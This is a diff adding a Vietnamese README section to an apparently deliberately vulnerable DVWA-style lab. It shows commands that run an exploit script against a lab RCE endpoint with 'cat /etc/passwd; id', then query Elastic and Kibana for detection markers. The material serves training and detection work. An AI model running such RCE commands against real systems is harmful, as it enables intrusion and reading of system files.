@@ -13,6 +13,32 @@ có mức **Vulnerable / Patched** để đối chiếu — kiểu DVWA.
 
 ![Portal](docs/portal-rce-exec.png)
 
+## Demo tấn công "thật" từ máy attacker (không dùng portal)
+
+**Tài liệu:** [docs/DEMO-FLOW.md](docs/DEMO-FLOW.md) — quy trình 6 bước.
+
+```powershell
+# 1. Recon — check target có vulnerable không
+python exploit-remote.py --target http://10.1.50.20:4001/action --check
+
+# 2. Tấn công RCE
+python exploit-remote.py --target http://10.1.50.20:4001/action `
+    --cmd "cat /etc/passwd; id"
+
+# (connection treo là expected — gadget chiếm thenable, output chỉ nằm server-side)
+
+# 3. Verify trong Elastic
+python es-query.py --kw "__PWN_BEGIN__" --since 15
+python es-query.py --kw "__EXEC_CMD__" --since 15
+python es-query.py --kw "Allowed memory size" --index logs-system.syslog-default
+
+# 4. Kibana KQL
+#    message: "__EXEC_CMD__" or message: "__PWN_BEGIN__"
+```
+
+Xem mục "tools" trong [docs/TOOLS-REFERENCE.md](docs/TOOLS-REFERENCE.md) — phân vai
+`remote.py` / `attack.py` / `exploit-remote.py` / `es-query.py`.
+
 ## 1. Chạy nhanh
 
 ```powershell
